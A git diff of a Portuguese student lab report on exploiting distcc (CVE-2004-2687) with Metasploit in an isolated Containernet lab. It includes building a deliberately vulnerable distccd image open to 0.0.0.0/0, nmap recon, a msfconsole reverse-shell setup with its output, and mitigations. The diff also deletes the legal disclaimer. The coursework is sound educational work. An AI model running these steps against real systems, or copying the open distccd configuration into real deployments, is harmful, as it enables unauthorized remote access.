@@ -1,10 +1,14 @@
 <a name="exploracao-distcc-metasploit"></a>
-# Exploração da Vulnerabilidade distcc (CVE-2004-2687) com Metasploit
+# Exploração da Vulnerabilidade distcc (CVE-2004-2687) com Metasploit Framework
 
-**Disciplina:** Segurança da Informação — UFRN/IMD
+**Disciplina:** Segurança da Informação - UFRN/IMD
+
 **Professor:** Ramon Fontes
+
 **Aluno:** Nathan Martes Passos de Oliveira
+
 **Atividade:** Exploitation and Post-Exploitation (Capítulo 6)
+
 **Imagem publicada:** `nmpo/vulnerable-distcc:v1`
 
 ---
@@ -13,24 +17,16 @@
 
 Este documento descreve, de forma reproduzível, a exploração da vulnerabilidade
 **CVE-2004-2687** no serviço `distccd` (daemon de compilação distribuída). O
-cenário usa o Containernet/Mininet-WiFi com dois nós — **Alice** (alvo vulnerável)
-e **Chuck** (estação de ataque) — seguindo o mesmo padrão didático do Capítulo 6.
+cenário usa o Containernet/Mininet-WiFi com dois nós: **Alice** (alvo vulnerável)
+e **Chuck** (estação de ataque).
 
 A vulnerabilidade foi escolhida por representar uma classe distinta das exploradas
 em sala: trata-se de **execução remota de comando (RCE) por ausência total de
 autenticação** no daemon, e não de backdoor inserido em código (vsFTPd/UnrealIRCd)
 nem de força bruta de credenciais (SSH/PostgreSQL). Como o serviço não vinha
 iniciado automaticamente na imagem base, foi construída e publicada uma imagem
-própria no Docker Hub, garantindo a reprodutibilidade por parte do professor.
+própria no Docker Hub, garantindo a reprodutibilidade.
 
-## Disclaimer
-
-Esta atividade deve ser realizada exclusivamente dentro da topologia virtual
-isolada (Containernet/Mininet-WiFi), contra as imagens Docker intencionalmente
-vulneráveis fornecidas para fins didáticos. As técnicas e módulos aqui descritos
-não devem ser usados contra sistemas, redes ou serviços de terceiros sem
-autorização explícita — isso poderá configurar crime de acordo com a legislação
-vigente (Lei 12.737/2012).
 
 ## Table of Contents
 
@@ -44,8 +40,7 @@ vigente (Lei 12.737/2012).
 - [6. Reconhecimento (nmap)](#reconhecimento)
 - [7. Exploração (msfconsole)](#exploracao)
 - [8. Evidência de pós-exploração](#evidencia)
-- [9. Comparação Samba × distcc](#comparacao)
-- [10. Causa raiz e mitigação](#causa-raiz)
+- [9. Causa raiz e mitigação](#causa-raiz)
 
 ---
 
@@ -53,17 +48,16 @@ vigente (Lei 12.737/2012).
 ## 1. Escolha da vulnerabilidade
 
 Foi escolhido o serviço **`distccd` (CVE-2004-2687)** por ser uma classe de
-vulnerabilidade diferente das exploradas em sala e das já escolhidas por colegas
-(Samba/usermap_script — CVE-2007-2447 — e Java RMI — CVE-2011-3556).
+vulnerabilidade diferente das exploradas em sala e das já escolhidas por colegas.
 
-Enquanto o Samba explora *injeção de comando por sanitização falha* e os backdoors
-do capítulo exploram *código malicioso inserido no código-fonte*, o distcc explora
+Enquanto o Samba, feito por mim anteriormente e conduzido por outro colega, explora *injeção de comando por sanitização falha* e os backdoors
+do vistos em sala exploram *código malicioso inserido no código-fonte*, o distcc explora
 **execução remota de comando por ausência total de autenticação** no daemon de
-compilação distribuída — um vetor conceitualmente distinto, baseado em falha de
+compilação distribuída, um vetor conceitualmente distinto, baseado em falha de
 projeto/configuração.
 
 <a name="construcao-imagem"></a>
-## 2. Construção da imagem vulnerável
+## 2. Construção da minha imagem vulnerável
 
 O serviço `distccd` já está presente na imagem base `ramonfontes/vulnerable` e já
 vem pré-configurado em modo vulnerável, porém **não é iniciado automaticamente**
@@ -87,7 +81,7 @@ cat /etc/default/distcc
 # LISTENER="0.0.0.0"          <- escuta em todas as interfaces
 
 grep -i distcc /services.sh
-# (sem retorno — o daemon NÃO sobe automaticamente)
+# (sem retorno, ou seja, o daemon NÃO sobe automaticamente)
 ```
 
 Adicione a linha que inicia o daemon junto com a topologia:
@@ -95,12 +89,6 @@ Adicione a linha que inicia o daemon junto com a topologia:
 ```bash
 echo 'distccd --daemon --allow 0.0.0.0/0 --listen 0.0.0.0 -p 3632' >> /services.sh
 ```
-
-Significado das flags:
-- `--daemon` — executa em segundo plano
-- `--allow 0.0.0.0/0` — aceita conexões de qualquer origem (torna explorável)
-- `--listen 0.0.0.0` — escuta em todas as interfaces
-- `-p 3632` — porta padrão do distcc
 
 Teste manualmente antes de salvar a imagem:
 
@@ -115,10 +103,6 @@ netstat -ltnp | grep 3632
 tcp   0   0 0.0.0.0:3632   0.0.0.0:*   LISTEN
 ```
 
-> O aviso `distccd[..] Warning: no such user as "distcc"` é inofensivo: o daemon
-> cai para um usuário sem privilégio. Isso é coerente com o shell de baixo
-> privilégio obtido na exploração.
-
 Saia do container:
 
 ```bash
@@ -128,7 +112,7 @@ exit
 <a name="publicacao"></a>
 ## 3. Publicação no Docker Hub
 
-Para permitir a reprodução pelo professor, a imagem modificada é publicada sob
+Para permitir a reprodução, a imagem modificada foi publicada sob
 conta própria (`nmpo`).
 
 ```bash
@@ -137,15 +121,9 @@ sudo docker login
 sudo docker push nmpo/vulnerable-distcc:v1
 ```
 
-**Resultado esperado** (apenas a camada modificada é enviada; as demais são
-referenciadas da imagem base):
+**Resultado esperado:** apenas a camada modificada é enviada; as demais são
+referenciadas da imagem base
 
-```
-5d2d42bf69da: Pushed
-3dfb77d21292: Mounted from ramonfontes/vulnerable
-...
-v1: digest: sha256:7877bf3eb373d8a283c73a3508f67ea3454fa6ed4240bf1ed71d26cc44aeec4f size: 2207
-```
 
 ### Dockerfile equivalente (reprodutibilidade)
 
@@ -173,10 +151,8 @@ sudo docker push nmpo/vulnerable-distcc:v1
 <a name="topologia"></a>
 ## 4. Script de topologia
 
-O script `lab-metasploit.py` segue o padrão do Capítulo 6. A única adaptação é a
-imagem de **Alice**, que passa a usar a imagem própria (`nmpo/vulnerable-distcc:v1`);
-**Chuck** mantém a imagem do professor (`ramonfontes/seguranca`), atualizada,
-que já contém o Metasploit e o nmap.
+O script `lab-metasploit.py` segue o padrão do capítulo 6 do network-security. A única adaptação é a
+imagem de **Alice**, que passa a usar a minha imagem própria (`nmpo/vulnerable-distcc:v1`);
 
 ```python
 #!/usr/bin/python
@@ -252,19 +228,14 @@ sudo mn -c
 sudo python3 lab-metasploit.py
 ```
 
-Um terminal de Chuck abre automaticamente (via `makeTerm`).
-
 <a name="reconhecimento"></a>
 ## 6. Reconhecimento (nmap)
 
-A partir do terminal de Chuck, identifique o serviço e a versão na porta alvo:
+A partir do terminal de Chuck que abriu automaticamente, identifique o serviço e a versão na porta alvo:
 
 ```bash
 chuck# nmap -sV 10.200.0.1 -p 3632
 ```
-
-- `-sV` — detecção de versão do serviço (confirma a versão vulnerável)
-- `-p 3632` — limita o scan à porta do distcc
 
 **Resultado esperado:**
 
@@ -314,10 +285,10 @@ msf exploit(unix/misc/distcc_exec) > exploit
 ```
 
 Significado de cada parâmetro:
-- `RHOSTS 10.200.0.1` — alvo remoto (Alice)
-- `payload cmd/unix/reverse` — reverse shell Unix (o alvo conecta de volta ao atacante)
-- `LHOST 10.200.0.2` — IP de Chuck, para onde o alvo "liga de volta"
-- `LPORT 4444` — porta em que Chuck fica à escuta
+- `RHOSTS 10.200.0.1` define nosso alvo Alice
+- `payload cmd/unix/reverse` aplica o reverse shell Unix (o alvo conecta de volta ao atacante)
+- `LHOST 10.200.0.2` define o ip de Chuck, para onde o alvo "liga de volta"
+- `LPORT 4444` define a porta em que Chuck fica à escuta
 
 **Resultado esperado:**
 
@@ -371,55 +342,17 @@ alice-eth0  Link encap:Ethernet  HWaddr 00:00:00:00:00:01
 O retorno confirma shell remoto no host alvo (`alice`, 10.200.0.1), via reverse
 shell conectado a Chuck (10.200.0.2:4444), executando como o usuário `daemon`.
 
-<a name="comparacao"></a>
-## 9. Comparação Samba × distcc (pós-exploração)
-
-| Aspecto | Samba (usermap_script) | distcc (distcc_exec) |
-|---|---|---|
-| CVE | CVE-2007-2447 | CVE-2004-2687 |
-| Classe da falha | Injeção de comando (sanitização falha) | RCE por ausência de autenticação |
-| Porta | 139 / 445 | 3632 |
-| Usuário do shell | **root** (uid=0) | **daemon** (uid=1) |
-| Impacto imediato | Controle total do sistema | Acesso limitado ao usuário do serviço |
-| Próximo passo do atacante | Já é root — pivotar/persistir | **Escalar privilégio** (daemon → root) |
-
-**Análise:** embora ambos resultem em execução remota de código, o impacto
-imediato difere pelo **princípio do menor privilégio**. O Samba rodava como root,
-tornando o comprometimento total de imediato. Já o `distccd` roda sob o usuário
-`daemon`, de baixo privilégio — o atacante obtém apenas um ponto de apoio inicial
-e precisaria de uma **escalada de privilégio local** (explorando outra falha) para
-chegar a root. Isso ilustra, na prática, por que executar serviços com usuários
-dedicados e sem privilégio é uma defesa em profundidade eficaz: não impede a
-invasão, mas limita seu alcance.
 
 <a name="causa-raiz"></a>
-## 10. Causa raiz e mitigação
+## 9. Causa raiz e mitigação
 
 ### Causa raiz (CVE-2004-2687)
 
-O `distccd` aceita e executa tarefas de compilação de **qualquer cliente da rede,
-sem qualquer autenticação**. Como a tarefa de compilação pode conter comandos a
-executar, um atacante embute comandos arbitrários que o daemon executa no host. O
-problema é agravado pela configuração `ALLOWEDNETS="0.0.0.0/0"`, que libera toda
-origem.
+O `distccd` aceita e executa tarefas de compilação de qualquer cliente da rede, sem qualquer autenticação. Como a tarefa de compilação pode conter comandos a executar, um atacante embute comandos arbitrários que o daemon roda no host. O problema é agravado pela configuração `ALLOWEDNETS="0.0.0.0/0"`, que libera toda origem. Comparando com o **Samba** - que eu tinha feito anteriormente -, embora ambos resultem em execução remota de código, o impacto imediato difere pelo princípio do menor privilégio. **O Samba rodava como root**, então o comprometimento foi total de imediato. Já **o distccd roda sob o usuário daemon, de baixo privilégio**. O atacante obtém apenas um ponto de apoio inicial e precisaria de uma escalada de privilégio local (aí já seria necessário explorar outras possíveis falhas) para chegar a root. Isso ilustra, na prática, por que rodar serviços com usuários dedicados e sem privilégio é uma defesa em profundidade eficaz, pois não impede a invasão, mas limita seu alcance.
 
 ### Mitigações
 
-- **Restringir a origem das conexões** (`--allow`/`ALLOWEDNETS` para IPs/sub-redes
-  confiáveis, nunca `0.0.0.0/0`) — **mitigação mais eficaz**, pois corrige a causa
-  raiz: reintroduz a barreira de controle de acesso ausente. Como o distccd não
-  possui autenticação própria, limitar quem pode falar com ele impede o ataque na
-  etapa inicial.
-- Firewall bloqueando a porta 3632 de origens externas (camada complementar).
-- Executar o distcc apenas dentro de uma rede de build isolada (contenção de escopo).
-- Desativar o serviço se não for necessário.
+Referente às medidas de mitigação, a mais eficaz é a **restrição da origem das conexões (o  --allow/ALLOWEDNETS a IPs/sub-redes confiáveis, nunca 0.0.0.0/0)**, pois ele ataca a causa raiz e não os sintomas dele. Como o `distccd` só existe pois ele executa comandos de qualquer cliente sem autenticação, a barreira mais efetiva é limitar quem pode falar com ele. Mesmo que o serviço continue sem autenticar, um atacante fora da lista de origens permitidas não consegue nem iniciar o ataque.
 
-Em produção, a prática recomendada é combinar a restrição de origem com firewall e
-segmentação de rede (defesa em profundidade).
+Há outras formas de mitigação, porém eficazes contra apenas os sintomas. **Um Firewall bloqueando a porta 3632 de origens externas**, dependerá ainda de um FW correto e ativo, caso seja desabilitado, a vulnerabilidade acontece. **Executar o distcc somente dentro de uma rede de build isolada**, mas se houver uma máquina comprometida dentro da rede isolada, ainda sim vai ser explorado o distccd livremente. E, **desativar o serviço se não for necessário**, aparenta ser o mais seguro, pois se não existe, não há como acontecer ataques, porém só vai ser efetiva caso o distcc não seja necessário.
 
-## Referências
-
-- Metasploitable 2 Exploitability Guide (Rapid7)
-- CVE-2004-2687 — https://www.cvedetails.com/cve/CVE-2004-2687/
-- Capítulo 6 — *Exploitation and Post-Exploitation* (material da disciplina)
-- Imagens Docker: `ramonfontes/vulnerable`, `ramonfontes/seguranca`, `nmpo/vulnerable-distcc:v1`
